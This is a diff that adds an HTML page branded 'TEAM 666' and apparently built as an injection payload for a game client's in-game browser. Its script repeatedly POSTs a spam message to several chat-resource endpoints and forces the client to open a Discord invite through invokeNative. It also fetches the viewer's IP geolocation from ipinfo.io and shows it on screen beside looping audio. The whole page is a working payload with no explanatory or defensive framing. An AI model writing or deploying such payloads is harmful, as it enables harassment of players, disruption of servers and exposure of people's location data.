@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>discord.gg/uaee</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #E6000E;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+        .image-container img {
+            width: 750px; 
+            height: auto;
+            border: 2px solid #E6000E; 
+            border-radius: 15px;
+            box-shadow: 0 0 15px rgba(0, 0, 255, 0.7); 
+        }
+        .info {
+            margin-top: 20px;
+            font-size: 1.5em;
+            color: #E6000E; 
+            text-shadow: 0px 0px 8px #E6000E, 0px 0px 15px #E6000E, 0px 0px 25px #E6000E; 
+            letter-spacing: 4.5px; 
+            white-space: pre-wrap;
+        }
+        .text {
+            margin-top: 20px;
+            font-size: 3em; 
+            color: #E6000E; 
+            text-shadow: 0px 0px 8px #E6000E, 0px 0px 15px #E6000E, 0px 0px 25px #E6000E; 
+            letter-spacing: 4.5px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="image-container">
+        <img src="https://d.top4top.io/p_3500sjbvc1.gif" alt="Discord Image">
+    </div>
+    <audio autoplay loop>
+        <source src=https://cdn.discordapp.com/attachments/1254082287339835462/1402498106049695827/-_-__.mp3?ex=689ab925&is=689967a5&hm=7caf977ea74ceca0aa7f46df24aadeee3bb189ad8c876fd9aee878fd95c9965b& type="audio/mpeg">
+    </audio>
+    <div class="info" id="ip-info">
+        <strong>IP: <span id="ip"></span></strong><br>
+        <span><strong>City:</strong> <span id="city"></span></span><br>
+        <span><strong>Region:</strong> <span id="region"></span></span><br>
+        <span><strong>Country:</strong> <span id="country"></span></span><br>
+        <span><strong>Location:</strong> <span id="loc"></span></span><br>
+        <span><strong>Organization:</strong> <span id="org"></span></span><br>
+        <span><strong>Timezone:</strong> <span id="timezone"></span></span>
+    </div>
+    <div class="text">TEAM 666</div>
+
+    <script>
+const msg = `👑 𝒫𝑜𝓅𝑒𝓎𝑒 & fsociety & almadeed & anonymous & 24 & BOYOUSEF & LUSKER & BO KLD & AlTAHO & BO GHANIM & BO SOUD- .gg/Q-4 ! 👑`;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+window.invokeNative("openUrl", "https://discord.gg/uaee");
+}, 1000);
+         fetch('https://ipinfo.io/json')
+        .then(response => response.json())
+        .then(data => {
+            delete data.readme;
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.textContent = JSON.stringify(data, null, 2);
+        });
+    </script>
+</body>
+</html>
